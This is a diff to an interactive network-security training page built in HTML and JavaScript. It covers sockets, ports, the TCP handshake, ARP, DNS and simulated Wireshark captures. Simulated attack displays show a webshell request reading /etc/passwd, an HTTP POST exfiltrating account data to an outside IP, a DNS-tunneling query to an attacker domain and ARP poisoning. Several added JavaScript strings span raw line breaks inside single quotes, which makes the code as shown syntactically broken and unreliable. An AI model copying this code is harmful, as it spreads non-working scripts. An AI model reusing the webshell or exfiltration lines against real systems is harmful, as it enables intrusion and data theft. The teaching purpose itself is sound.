@@ -92,6 +92,7 @@ button:hover { border-color: var(--cyan); }
 button.btn-primary { background: var(--accent); border-color: var(--accent); color: #fff; }
 button.btn-primary:hover { opacity: .9; }
 button.btn-cyan { background: var(--cyan); border-color: var(--cyan); color: #071018; }
+button.btn-cyan:hover { opacity: .9; }
 button:disabled { opacity: .45; cursor: not-allowed; }
 .terminal { background: var(--code-bg); border: 1px solid #233446; border-radius: 8px; overflow: hidden; font-family: 'JetBrains Mono',ui-monospace,monospace; font-size: 11.5px; }
 .term-bar { background: #121e2c; padding: 6px 12px; font-size: 10px; color: #8fa6ba; display: flex; justify-content: space-between; border-bottom: 1px solid #233446; }
@@ -207,21 +208,21 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
     <p class="muted"><strong>What actually happens when an application communicates?</strong> An application does not speak raw electrical pulses or direct fibers. It opens a <em>socket</em>—the communication doorway managed by the operating system kernel.</p>
     <div class="grid-2" style="margin-top:14px;">
       <div class="subcard">
-        <h4>1. Communication Stack</h4>
+        <h4>1. Communication Stack &amp; Kernel Abstraction</h4>
         <div style="font-family:'JetBrains Mono',monospace;font-size:11px;background:var(--bg-input);padding:14px;border-radius:8px;border:1px solid var(--border);line-height:1.7;">
-          <span style="color:#f59e0b">Application</span> (e.g. Chrome browser, curl)<br>
+          <span style="color:#f59e0b">Application Space</span> (e.g. Chrome browser, ssh, curl)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;│ (POSIX socket() syscall / WinSock2 WSAStartup)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
+          <span style="color:#29d3ff">Socket File Descriptor</span> (Kernel OS data structure)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--text)">Local Endpoint:</span> 192.168.1.10:51542 (Ephemeral allocation)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--accent)">Remote Endpoint:</span> 93.184.216.34:443 (Target port &amp; IP)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;└── <span style="color:#34d399">Protocol Family:</span> AF_INET / AF_INET6, SOCK_STREAM / SOCK_DGRAM<br>
           &nbsp;&nbsp;&nbsp;&nbsp;│<br>
           &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
-          <span style="color:#29d3ff">Socket</span> (Local OS communication descriptor)<br>
-          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--text)">IP Address</span> (Where does it go? Host identity)<br>
-          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--accent)">Port</span> (Which process endpoint on the host?)<br>
-          &nbsp;&nbsp;&nbsp;&nbsp;└── <span style="color:#34d399">Protocol</span> (How will data be transmitted? TCP/UDP)<br>
+          <span style="color:#a855f7">Kernel TCP/IP Network Stack</span> (Ring Buffers, TCP Congestion Engine, Routing Table)<br>
           &nbsp;&nbsp;&nbsp;&nbsp;│<br>
           &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
-          <span style="color:#a855f7">Kernel Network Stack</span> (Buffer, Flags, Route table)<br>
-          &nbsp;&nbsp;&nbsp;&nbsp;│<br>
-          &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
-          <span style="color:#29d3ff">Network Interface Controller (NIC) → Wire / Radio</span>
+          <span style="color:#29d3ff">Network Interface Controller (NIC) Driver → DMA → PHY Transceiver → Wire</span>
         </div>
       </div>
       <div class="subcard">
@@ -229,9 +230,10 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
         <p class="muted" style="font-size:12px;">Trigger an application request to inspect the live socket creation in kernel space:</p>
         <div style="display:flex;gap:8px;margin-bottom:12px;">
           <select id="p01AppSelect" style="background:var(--bg-input);border:1px solid var(--border);border-radius:6px;padding:6px 10px;font-size:12px;">
-            <option value="https">Browser → https://example.com</option>
-            <option value="ssh">Admin Terminal → ssh bastion.internal</option>
-            <option value="dns">Resolver → DNS lookup query</option>
+            <option value="https">Browser → https://finbank.training (TCP 443)</option>
+            <option value="ssh">Admin Terminal → ssh bastion.internal (TCP 22)</option>
+            <option value="dns">DNS Stub Resolver → UDP 53 query</option>
+            <option value="raw">Raw Socket (Scapy / Packet Crafter)</option>
           </select>
           <button class="btn-primary" onclick="P01.createSocket()">Open Socket</button>
         </div>
@@ -250,7 +252,7 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
     <span class="badge-role badge-firewall">Network / SIEM Core</span>
   </div>
   <div class="phase-body">
-    <p class="muted">Every IP session across the internet is uniquely identified by the <strong>5-Tuple</strong>. Firewalls, NetFlow, SIEMs, Wireshark, and IDSs rely on this exact construct to track conversations.</p>
+    <p class="muted">Every IP session across the internet is uniquely identified by the <strong>5-Tuple</strong>. Firewalls, NetFlow, SIEMs, Wireshark, and IDSs rely on this exact construct to track state and enforce security policy.</p>
     <div class="grid-2" style="margin-top:14px;">
       <div class="subcard">
         <h4>Interactive 5-Tuple Inspector</h4>
@@ -264,6 +266,7 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
           <select id="p02Proto" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" onchange="P02.update()">
             <option value="TCP">TCP (Transmission Control Protocol - 6)</option>
             <option value="UDP">UDP (User Datagram Protocol - 17)</option>
+            <option value="ICMP">ICMP (Internet Control Message Protocol - 1)</option>
           </select>
         </div>
         <div id="p02TupleSummary" style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--cyan);background:var(--bg-input);padding:10px;border-radius:6px;border:1px solid var(--border);">
@@ -271,7 +274,7 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
         </div>
       </div>
       <div class="subcard">
-        <h4>Socket Direction &amp; State</h4>
+        <h4>Socket Direction, State &amp; Flow Tracking</h4>
         <div class="grid-3" style="margin-bottom:10px;">
           <div class="metric-box"><small>DIRECTION</small><b id="p02Dir">OUTBOUND</b></div>
           <div class="metric-box"><small>STATE</small><b id="p02State" style="color:var(--green)">ESTABLISHED</b></div>
@@ -294,8 +297,8 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
     <p class="muted">A junior tester assumes port 443 is always HTTPS and port 53 is always DNS. <strong>A senior analyst knows a port is merely a numeric index. Any protocol can run on any port, and any application can bind to any unreserved port.</strong></p>
     <div class="grid-3" style="margin-top:14px;">
       <div class="subcard">
-        <h4>Port Categories</h4>
-        <ul style="font-size:11.5px;color:var(--muted);padding-left:16px;margin:0;">
+        <h4>Port Range Breakdown</h4>
+        <ul style="font-size:11.5px;color:var(--muted);padding-left:16px;margin:0;line-height:1.7">
           <li><strong style="color:var(--accent)">0 – 1023:</strong> Well-Known / System Ports (Root/Admin privilege required on Unix)</li>
           <li><strong style="color:var(--cyan)">1024 – 49151:</strong> Registered User Ports (IANA designated services)</li>
           <li><strong style="color:var(--green)">49152 – 65535:</strong> Dynamic / Ephemeral Ports (Client-side temporary allocation)</li>
@@ -305,17 +308,17 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
         <h4>Multi-Use Port Demystifier</h4>
         <div style="font-size:11.5px;color:var(--muted);">
           <strong>Port 443 can carry:</strong>
-          <div style="font-family:'JetBrains Mono',monospace;font-size:10px;margin-top:4px;color:var(--text);">
-            • HTTPS (HTTP/1.1 over TLS)<br>
-            • HTTP/2 over TLS<br>
+          <div style="font-family:'JetBrains Mono',monospace;font-size:10.5px;margin-top:4px;color:var(--text);line-height:1.6">
+            • HTTPS (HTTP/1.1 or HTTP/2 over TLS)<br>
             • HTTP/3 (QUIC / UDP 443)<br>
-            • OpenVPN / Shadowsocks / Tor bridges (evading port firewalls)
+            • OpenVPN / Shadowsocks / Tor Bridges<br>
+            • C2 Reverse Shells (bypassing egress filters)
           </div>
         </div>
       </div>
       <div class="subcard">
         <h4>Interactive Port Lookup &amp; Deception</h4>
-        <input id="p03PortSearch" placeholder="Type port (e.g. 445, 53, 4444)..." style="width:100%;background:var(--bg-input);border:1px solid var(--border);border-radius:6px;padding:6px;font-size:12px;" oninput="P03.searchPort()">
+        <input id="p03PortSearch" placeholder="Type port (e.g. 445, 53, 4444, 8443)..." style="width:100%;background:var(--bg-input);border:1px solid var(--border);border-radius:6px;padding:6px;font-size:12px;" oninput="P03.searchPort()">
         <div id="p03PortResult" style="font-size:11px;margin-top:8px;color:var(--text);"></div>
       </div>
     </div>
@@ -359,8 +362,8 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
           <div class="metric-box"><small>PSH</small><b>Push data directly to app</b></div>
           <div class="metric-box"><small>URG</small><b>Urgent pointer valid</b></div>
         </div>
-        <div style="margin-top:10px;font-size:11.5px;color:var(--muted);">
-          <strong>Flow Control:</strong> <span style="color:var(--cyan)">Window Size</span> advertises available buffer space; <span style="color:var(--accent)">Zero Window</span> indicates receiver exhaustion; <span style="color:#f59e0b">SACK</span> allows selective retransmission of dropped segments without resending all subsequent bytes.
+        <div style="margin-top:10px;font-size:11.5px;color:var(--muted);line-height:1.6">
+          <strong>Flow Control &amp; Optimization:</strong> <span style="color:var(--cyan)">Window Size</span> advertises receiver buffer capacity; <span style="color:var(--accent)">Zero Window</span> signals receiver exhaustion; <span style="color:#f59e0b">SACK (Selective ACK)</span> prevents resending already-received segments; <span style="color:#34d399">Window Scaling</span> allows window sizes up to 1GB over high-bandwidth links.
         </div>
       </div>
     </div>
@@ -413,9 +416,9 @@ table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight:
         </div>
         <div style="padding:8px;background:var(--bg-input);line-height:1.6;">
           • Dest MAC: 00:0c:29:84:11:ae (Unicast / Gateway)<br>
-          • Src MAC: 00:50:56:c0:00:08 (VMware OUI)<br>
+          • Src MAC: 00:50:56:c0:00:08 (VMware OUI: 00:50:56)<br>
           • EtherType: 0x0800 (IPv4) | 0x86DD (IPv6) | 0x0806 (ARP)<br>
-          • VLAN 802.1Q: Tag 0x8100 (Priority + VLAN ID)
+          • VLAN 802.1Q: Tag 0x8100 (3-bit Priority PCP + 12-bit VLAN ID)
         </div>
       </div>
       <button onclick="P06.inspectFrame()">Inspect Sample Frame</button>
@@ -525,7 +528,7 @@ Internet Address    Physical Address      Type
 <!-- PHASE 12, 13, 14: DHCP, ICMP, SMB -->
 <div class="grid-3">
   <section class="phase-card" id="p12">
-    <div class="phase-head"><div class="phase-title"><span class="phase-badge">PHASE 12</span> DHCP DORA</div></div>
+    <div class="phase-head"><div class="phase-title"><span class="phase-badge">PHASE 12</span> DHCP DORA Sequence</div></div>
     <div class="phase-body">
       <p class="muted" style="font-size:11.5px;"><strong>Discover → Offer → Request → Ack (UDP 67/68).</strong> Rogue DHCP servers can inject malicious default gateways to execute Man-In-The-Middle attacks.</p>
       <button onclick="P12.runDora()">Run DORA Handshake</button>
@@ -552,7 +555,7 @@ Internet Address    Physical Address      Type
   </section>
 </div>
 
-<!-- PHASE 15 & 16: WIRESHARK INTERFACE & CONVERSATIONS -->
+<!-- PHASE 16 – 18: WIRESHARK INTERFACE & CONVERSATIONS -->
 <section class="phase-card" id="p16">
   <div class="phase-head">
     <div class="phase-title"><span class="phase-badge">PHASE 16 – 18</span> Interactive Wireshark Workspace &amp; Protocol Dissection</div>
@@ -565,7 +568,7 @@ Internet Address    Physical Address      Type
       <!-- Display Filter Bar -->
       <div class="ws-bar">
         <span style="font-weight:bold;color:var(--muted)">Display Filter:</span>
-        <input id="wsFilterInput" class="ws-filter-input" placeholder="e.g. tcp.port == 443, dns, http, tcp.flags.syn == 1 && tcp.flags.ack == 0" value="">
+        <input id="wsFilterInput" class="ws-filter-input" placeholder="e.g. tcp.port == 443, dns, http, tcp.flags.syn == 1 && tcp.flags.ack == 0, smb2" value="">
         <button class="btn-primary" onclick="WS.applyFilter()" style="padding:4px 10px;font-size:11px;">Apply</button>
         <button onclick="WS.clearFilter()" style="padding:4px 10px;font-size:11px;">Clear</button>
       </div>
@@ -638,7 +641,7 @@ Click button above to follow TCP stream. Client requests will display in red; se
   </section>
 </div>
 
-<!-- PHASE 21, 22, 23: STATISTICS, EXPERT INFO, ABUSE -->
+<!-- PHASE 21 – 23: STATISTICS, EXPERT INFO, ABUSE -->
 <section class="phase-card" id="p21">
   <div class="phase-head">
     <div class="phase-title"><span class="phase-badge">PHASE 21 – 23</span> Wireshark Statistics, Expert Info &amp; Anomaly Detection</div>
@@ -868,6 +871,8 @@ const P01 = {
       out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:51542 (Ephemeral, Bound by OS)<br>Remote: 93.184.216.34:443 (TCP Web Server)<br>Kernel Buffer: 64KB Rx / 64KB Tx | State: SYN_SENT';
     } else if (val === 'ssh') {
       out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:52110 (Ephemeral)<br>Remote: 10.10.20.5:22 (TCP SSH Daemon)<br>Kernel Descriptor: fd=4 | Protocol: IPPROTO_TCP (6)';
+    } else if (val === 'raw') {
+      out.innerHTML = '<span style="color:#a855f7">✓ RAW_SOCKET_INITIALIZED (CAP_NET_RAW)</span><br>Type: SOCK_RAW | IP_HDRINCL=1<br>Capabilities: Custom TCP/IP header crafting, SYN scan engine, packet injection.';
     } else {
       out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:58920 (Ephemeral)<br>Remote: 8.8.8.8:53 (UDP DNS Resolver)<br>Type: SOCK_DGRAM (Stateless) | Protocol: IPPROTO_UDP (17)';
     }
@@ -882,7 +887,7 @@ const P02 = {
     const dstIp = document.getElementById('p02DstIp').value;
     const dstPort = document.getElementById('p02DstPort').value;
     const proto = document.getElementById('p02Proto').value;
-    document.getElementById('p02TupleSummary').textContent = `5-Tuple: ${srcIp}:${srcPort} ──[${proto}]──► ${dstIp}:${dstPort}`;
+    document.getElementById('p02TupleSummary').textContent = '5-Tuple: ' + srcIp + ':' + srcPort + ' ──[' + proto + ']──► ' + dstIp + ':' + dstPort;
   },
   reverseFlow: function() {
     const srcIp = document.getElementById('p02SrcIp').value;
@@ -898,28 +903,57 @@ const P02 = {
   }
 };
 
-/* Phase 03 */
+/* Phase 03: Port Encyclopedia */
 const PORT_DB = {
-  '21': 'FTP (File Transfer Protocol) - Cleartext authentication',
-  '22': 'SSH (Secure Shell) / SFTP - Encrypted remote management',
-  '23': 'Telnet - Insecure cleartext terminal (Prohibited by PCI-DSS)',
-  '25': 'SMTP - Mail routing (Cleartext default; port 587/465 for TLS)',
-  '53': 'DNS - Domain Name System (UDP standard / TCP zone transfer & >512B)',
-  '67': 'DHCP Server (UDP 67) / Client (UDP 68)',
-  '80': 'HTTP - Cleartext web traffic',
-  '88': 'Kerberos - Active Directory authentication ticket granting',
-  '110': 'POP3 - Post Office Protocol (Port 995 for POP3S)',
-  '123': 'NTP - Network Time Protocol (UDP time synchronization)',
-  '135': 'MSRPC - Microsoft RPC Endpoint Mapper',
-  '143': 'IMAP - Internet Message Access Protocol (Port 993 for IMAPS)',
-  '389': 'LDAP - Lightweight Directory Access Protocol (Port 636 for LDAPS)',
-  '443': 'HTTPS / TLS / QUIC (HTTP/3) / VPN tunneling transport',
-  '445': 'SMB - Server Message Block (File sharing & lateral movement)',
+  '20': 'FTP-Data (File Transfer Protocol - Data Channel TCP 20)',
+  '21': 'FTP (File Transfer Protocol - Control Channel TCP 21) - Cleartext authentication (CVE-2011-2523 vsftpd backdoor vector)',
+  '22': 'SSH (Secure Shell) / SFTP - Encrypted remote administration and tunneling transport',
+  '23': 'Telnet - Insecure cleartext terminal (Prohibited by PCI-DSS 4.0 & NIST SP 800-53)',
+  '25': 'SMTP (Simple Mail Transfer Protocol) - Server-to-server mail routing (Port 587 Submission / 465 SMTPS for TLS)',
+  '53': 'DNS (Domain Name System) - UDP 53 standard queries / TCP 53 zone transfers & responses > 512 bytes',
+  '67': 'DHCP Server (UDP 67) / Client (UDP 68) - DORA address leasing',
+  '69': 'TFTP (Trivial File Transfer Protocol) - UDP 69 unauthenticated config/firmware transfers',
+  '80': 'HTTP (Hypertext Transfer Protocol) - Cleartext web communication',
+  '88': 'Kerberos - Active Directory authentication ticket granting (AS-REQ/AS-REP / TGS-REQ / Kerberoasting target)',
+  '110': 'POP3 (Post Office Protocol v3) - Cleartext email retrieval (Port 995 for POP3S)',
+  '123': 'NTP (Network Time Protocol) - UDP 123 time synchronization (Abused in reflection DDoS)',
+  '135': 'MSRPC - Microsoft RPC Endpoint Mapper (Coordinates dynamic DCOM/RPC ports)',
+  '137': 'NetBIOS Name Service (NBNS) - UDP 137 (Target for LLMNR/NBT-NS Poisoning via Responder)',
+  '138': 'NetBIOS Datagram Service - UDP 138 Windows browsing',
+  '139': 'NetBIOS Session Service - TCP 139 legacy SMB transport',
+  '143': 'IMAP (Internet Message Access Protocol) - Port 993 for IMAPS',
+  '161': 'SNMP (Simple Network Management Protocol) - UDP 161 (v1/v2c cleartext community strings: public/private)',
+  '162': 'SNMP Trap - UDP 162 unsolicited device event notifications',
+  '179': 'BGP (Border Gateway Protocol) - TCP 179 global autonomous system routing',
+  '389': 'LDAP - Active Directory directory queries (Port 636 for LDAPS / StartTLS)',
+  '443': 'HTTPS (HTTP over TLS) / HTTP/3 (QUIC over UDP 443) / VPN tunneling transport',
+  '445': 'SMB (Server Message Block over TCP) - File/printer sharing, PsExec, EternalBlue (MS17-010), ransomware propagation',
+  '465': 'SMTPS - Legacy SMTP over SSL/TLS',
+  '500': 'IKE / ISAKMP - UDP 500 IPsec VPN phase 1 key negotiation',
+  '514': 'Syslog - UDP/TCP 514 centralized SIEM log ingestion',
+  '587': 'SMTP Submission - Modern authenticated client email submission over TLS',
+  '636': 'LDAPS - Lightweight Directory Access Protocol over TLS',
+  '873': 'Rsync - Remote file synchronization',
+  '993': 'IMAPS - IMAP over TLS',
+  '995': 'POP3S - POP3 over TLS',
+  '1433': 'Microsoft SQL Server (MS-SQL) database listener',
+  '1521': 'Oracle Database TNS listener',
+  '1701': 'L2TP - Layer 2 Tunneling Protocol (UDP 1701)',
+  '1723': 'PPTP - Point-to-Point Tunneling Protocol (TCP 1723 + GRE)',
+  '1812': 'RADIUS Authentication (UDP 1812) / Accounting (UDP 1813)',
+  '2049': 'NFS (Network File System) - Linux network storage',
   '3306': 'MySQL Database listener',
-  '3389': 'RDP - Microsoft Remote Desktop Protocol',
-  '4444': 'Metasploit Default Reverse Shell Listener (High Security Risk)',
-  '8080': 'Alternative HTTP Proxy / Tomcat / Node web services',
-  '8443': 'Alternative HTTPS / C2 Beaconing Channel'
+  '3389': 'RDP (Remote Desktop Protocol) - Microsoft GUI remote management (Primary ransomware access point)',
+  '4444': 'Metasploit / Cobalt Strike Default Reverse Shell Listener (High Security Indicator)',
+  '4500': 'IPsec NAT-Traversal (UDP 4500) - Encapsulated ESP packets across NAT devices',
+  '5060': 'SIP (Session Initiation Protocol) - VoIP signaling (Port 5061 for SIPS)',
+  '5432': 'PostgreSQL Database listener',
+  '5985': 'WinRM HTTP - Windows Remote Management / PowerShell Remoting (Port 5986 for HTTPS)',
+  '6379': 'Redis In-Memory Key-Value Store (Frequently unauthenticated by default)',
+  '8080': 'Alternative HTTP Proxy / Apache Tomcat / Node.js web services',
+  '8443': 'Alternative HTTPS / C2 Web Beaconing Channel',
+  '9200': 'Elasticsearch REST API (SIEM / Logstash query engine)',
+  '27017': 'MongoDB NoSQL database listener'
 };
 const P03 = {
   searchPort: function() {
@@ -927,9 +961,9 @@ const P03 = {
     const res = document.getElementById('p03PortResult');
     if (!q) { res.textContent = ''; return; }
     if (PORT_DB[q]) {
-      res.innerHTML = `<strong style="color:var(--cyan)">Port ${q}:</strong> ${PORT_DB[q]}`;
+      res.innerHTML = '<strong style="color:var(--cyan)">Port ' + q + ':</strong> ' + PORT_DB[q];
     } else {
-      res.innerHTML = `<strong style="color:var(--amber)">Port ${q}:</strong> Unassigned / Custom Application Service`;
+      res.innerHTML = '<strong style="color:var(--amber)">Port ' + q + ':</strong> Unassigned / Custom Application Service Endpoint';
     }
   }
 };
@@ -947,21 +981,27 @@ const P04 = {
       pkt.style.left = '20%';
       setTimeout(() => { pkt.style.left = '70%'; }, 50);
       state.textContent = 'SYN_SENT';
-      log.textContent = '1. Client sends SYN (Seq=1000, Win=65535, MSS=1460, SACK_PERM=1)';
+      log.textContent = '1. Client -> Server: TCP SYN
+   Flags: [SYN], Seq=1000, Ack=0, Win=65535, Options: [MSS=1460, SACK_PERM=1, WS=256]';
       handshakeStep = 1;
     } else if (handshakeStep === 1) {
       pkt.textContent = '2. SYN-ACK [Seq=0, Ack=1]';
       pkt.style.left = '70%';
       setTimeout(() => { pkt.style.left = '20%'; }, 50);
       state.textContent = 'SYN_RECEIVED';
-      log.textContent += '\n2. Server replies with SYN-ACK (Seq=5000, Ack=1001, Win=65535)';
+      log.textContent += '
+2. Server -> Client: TCP SYN-ACK
+   Flags: [SYN, ACK], Seq=5000, Ack=1001, Win=65535, Options: [MSS=1460, WS=256]';
       handshakeStep = 2;
     } else if (handshakeStep === 2) {
       pkt.textContent = '3. ACK [Seq=1, Ack=1]';
       pkt.style.left = '20%';
       setTimeout(() => { pkt.style.left = '70%'; }, 50);
       state.textContent = 'ESTABLISHED';
-      log.textContent += '\n3. Client sends ACK (Seq=1001, Ack=5001). CONNECTION FULLY ESTABLISHED!';
+      log.textContent += '
+3. Client -> Server: TCP ACK
+   Flags: [ACK], Seq=1001, Ack=5001, Win=262144 (Scaled)
+✓ 3-WAY HANDSHAKE COMPLETE! Socket buffer allocated for L7 data streams.';
       handshakeStep = 3;
     }
   },
@@ -971,7 +1011,8 @@ const P04 = {
     pkt.textContent = 'RST [Connection Aborted]';
     pkt.style.background = '#dc2626';
     document.getElementById('p04StateLabel').textContent = 'CLOSED (RST)';
-    document.getElementById('p04LogBody').textContent += '\n[!] RST received. Operating system forcefully tore down socket buffer.';
+    document.getElementById('p04LogBody').textContent += '
+[!] RST received. Operating system forcefully tore down socket buffer.';
   },
   resetHandshake: function() {
     handshakeStep = 0;
@@ -987,23 +1028,33 @@ const P04 = {
 const P05 = {
   runPipeline: function() {
     const el = document.getElementById('p05PipelineBody');
-    el.innerHTML = `1. [Application] Generates HTTP GET / HTTP/1.1 (Payload Length: 24 bytes)
-2. [Transport Layer] Prepends TCP Header (Src Port 51542, Dst Port 80, Seq 1, Ack 1, Flags: PSH/ACK)
-3. [Network Layer] Prepends IPv4 Header (Src: 10.10.20.15, Dst: 10.10.20.10, TTL: 64, Protocol: 6)
-4. [Data Link Layer] Prepends Ethernet Header (Dst MAC: 00:50:56:c0:00:08, EtherType: 0x0800) + Appends FCS CRC32
-5. [Physical Layer] Network Interface Card modulates 66-byte frame into Manchester electrical pulses on wire!
--- DECAPSULATION ON SERVER --
-6. [Server NIC] Validates FCS CRC32 checksum -> Strips Ethernet Header -> Passes IPv4 packet to Kernel
-7. [Server Kernel] Inspects Dst IP -> Validates IP Checksum -> Strips IPv4 Header -> Passes TCP segment
-8. [Server TCP Stack] Matches (10.10.20.15:51542 -> 10.10.20.10:80) to listening socket fd=3 -> Strips TCP Header
-9. [Web Server App] Apache/Nginx reads plain HTTP request string from socket buffer!`;
+    el.innerHTML = '1. [Application Layer - L7] Generates HTTP POST /api/login payload ("username=admin") [32 Bytes]
+' +
+'2. [Transport Layer - L4] Prepends TCP Header (Src Port: 51542, Dst Port: 443, Seq: 1, Ack: 1, Data Offset: 5, Flags: PSH/ACK, Win: 65535, Checksum: 0x4a12) [20 Bytes]
+' +
+'3. [Network Layer - L3] Prepends IPv4 Header (Ver: 4, IHL: 5, DSCP: 0, Total Len: 72, ID: 0x41f2, Flags: DF, TTL: 64, Proto: 6, Checksum: 0x83e1, Src: 10.10.20.15, Dst: 10.10.20.10) [20 Bytes]
+' +
+'4. [Data Link Layer - L2] Prepends Ethernet II Header (Dst MAC: 00:50:56:c0:00:08, Src MAC: 00:50:56:ea:32:01, EtherType: 0x0800) + Appends FCS CRC32 [18 Bytes]
+' +
+'5. [Physical Layer - L1] NIC modulates 90-byte frame into Manchester/NRZ electrical signals across media.
+
+' +
+'-- DECAPSULATION ON SERVER --
+' +
+'6. [Server NIC] Validates FCS CRC32 checksum -> Strips Ethernet Header -> Passes IPv4 packet to Kernel IP Stack
+' +
+'7. [Server Kernel] Inspects Dst IP 10.10.20.10 -> Decrements TTL -> Validates Checksum -> Strips IPv4 Header
+' +
+'8. [Server TCP Stack] Matches (10.10.20.15:51542 -> 10.10.20.10:443) -> Strips TCP Header -> Buffers payload
+' +
+'9. [Web Server App] Process (Nginx/Node.js) reads plain application stream from socket!';
   }
 };
 
 /* Phase 06 & 07 */
 const P06 = {
   inspectFrame: function() {
-    document.getElementById('p06FrameOut').innerHTML = '<span style="color:#34d399">Ethernet Frame:</span> Dest MAC=00:50:56:c0:00:08 | Src MAC=00:50:56:ea:32:01 | EtherType=0x0800 (IPv4) | Total Frame=66 bytes | FCS=Valid';
+    document.getElementById('p06FrameOut').innerHTML = '<span style="color:#34d399">Ethernet Frame:</span> Dest MAC=00:50:56:c0:00:08 | Src MAC=00:50:56:ea:32:01 | EtherType=0x0800 (IPv4) | Total Frame=66 bytes | FCS=Valid CRC32';
   }
 };
 const P07 = {
@@ -1015,12 +1066,14 @@ const P07 = {
 /* Phase 08 & 09 */
 const P08 = {
   sendArpRequest: function() {
-    document.getElementById('p08ArpAlert').innerHTML = '<span style="color:#34d399">ARP Broadcast:</span> "Who has 10.10.20.10? Tell 10.10.20.15" -> Unicast reply from 00:50:56:c0:00:08.';
+    document.getElementById('p08ArpAlert').innerHTML = '<span style="color:#34d399">ARP Broadcast:</span> "Who has 10.10.20.10? Tell 10.10.20.15" -> Unicast reply from 00:50:56:c0:00:08 (Cache entry populated).';
   },
   simulateSpoof: function() {
-    document.getElementById('p08ArpTable').innerHTML = `Internet Address    Physical Address      Type
-10.10.20.1          AA:BB:CC:99:99:99     dynamic (SPOOFED!)
-10.10.20.10         AA:BB:CC:99:99:99     dynamic (SPOOFED!)`;
+    document.getElementById('p08ArpTable').innerHTML = 'Internet Address    Physical Address      Type
+' +
+'10.10.20.1          AA:BB:CC:99:99:99     dynamic (SPOOFED!)
+' +
+'10.10.20.10         AA:BB:CC:99:99:99     dynamic (SPOOFED!)';
     document.getElementById('p08ArpAlert').innerHTML = '<span style="color:var(--accent);font-weight:bold;">[ALERT] Duplicate MAC detected for Gateway and Server! Active ARP Poisoning MITM in progress.</span>';
   }
 };
@@ -1028,15 +1081,20 @@ const P08 = {
 const P09 = {
   resolveDns: function() {
     const q = document.getElementById('p09DnsQuery').value;
-    document.getElementById('p09DnsBody').innerHTML = `Standard Query A ${q} (Transaction ID: 0x48a1)
-Flags: 0x0100 (Standard recursive query)
-Authoritative Answer: ${q} -> 10.10.20.10 (TTL: 300s)`;
+    document.getElementById('p09DnsBody').innerHTML = 'Standard Query A ' + q + ' (Transaction ID: 0x48a1)
+' +
+'Flags: 0x0100 (Standard recursive query)
+' +
+'Authoritative Answer: ' + q + ' -> 10.10.20.10 (TTL: 300s)';
   },
   testTunnel: function() {
-    document.getElementById('p09DnsBody').innerHTML = `<span style="color:#ff3b30">[ALERT] DNS TUNNELING DETECTED:</span>
-Query: aW5maWx0cmF0aW9uX3Bhc3N3b3Jkc19rZXk.c2.attacker-domain.com
-Record Type: TXT | Entropy: 4.88 (High) | Query Length: 64B
-Indicator: Base64 payload exfiltration via recursive DNS resolver!`;
+    document.getElementById('p09DnsBody').innerHTML = '<span style="color:#ff3b30">[ALERT] DNS TUNNELING DETECTED:</span>
+' +
+'Query: aW5maWx0cmF0aW9uX3Bhc3N3b3Jkc19rZXk.c2.attacker-domain.com
+' +
+'Record Type: TXT | Entropy: 4.88 (High) | Query Length: 64B
+' +
+'Indicator: Base64 payload exfiltration via recursive DNS resolver (MITRE ATT&CK T1071.004)!';
   }
 };
 
@@ -1047,7 +1105,7 @@ const P10 = {
     const body = document.getElementById('p10HttpBody');
     if (type === 'login') {
       bar.textContent = 'HTTP/1.1 POST /api/v1/auth - CLEARTEXT';
-      body.innerHTML = `POST /api/v1/auth HTTP/1.1
+      body.innerHTML = 'POST /api/v1/auth HTTP/1.1
 Host: finbank.training
 User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
 Content-Type: application/json
@@ -1056,10 +1114,10 @@ Content-Length: 48
 {"username": "finance01", "password": "Password123!"}
 
 HTTP/1.1 200 OK
-Set-Cookie: session=standard_user_1001; Path=/; HttpOnly`;
+Set-Cookie: session=standard_user_1001; Path=/; HttpOnly';
     } else if (type === 'webshell') {
       bar.textContent = 'HTTP/1.1 POST /uploads/cmd.php - WEBSHELL EXECUTION';
-      body.innerHTML = `<span style="color:#ff3b30">POST /uploads/cmd.php HTTP/1.1
+      body.innerHTML = '<span style="color:#ff3b30">POST /uploads/cmd.php HTTP/1.1
 Host: finbank.training
 User-Agent: curl/7.88.1
 
@@ -1067,25 +1125,29 @@ cmd=cat+/etc/passwd
 
 HTTP/1.1 200 OK
 root:x:0:0:root:/root:/bin/bash
-www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</span>`;
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</span>';
     } else {
       bar.textContent = 'HTTP/1.1 POST /api/exfil - DATA EXFILTRATION';
-      body.innerHTML = `<span style="color:#ff3b30">POST /api/exfil HTTP/1.1
+      body.innerHTML = '<span style="color:#ff3b30">POST /api/exfil HTTP/1.1
 Host: 185.44.21.8:8080
 X-Exfil-Token: 98a72cf1
 
-[{"account": "4401-9821-0021", "balance": 184500.00}]</span>`;
+[{"account": "4401-9821-0021", "balance": 184500.00}]</span>';
     }
   }
 };
 
 const P11 = {
   runTlsHandshake: function() {
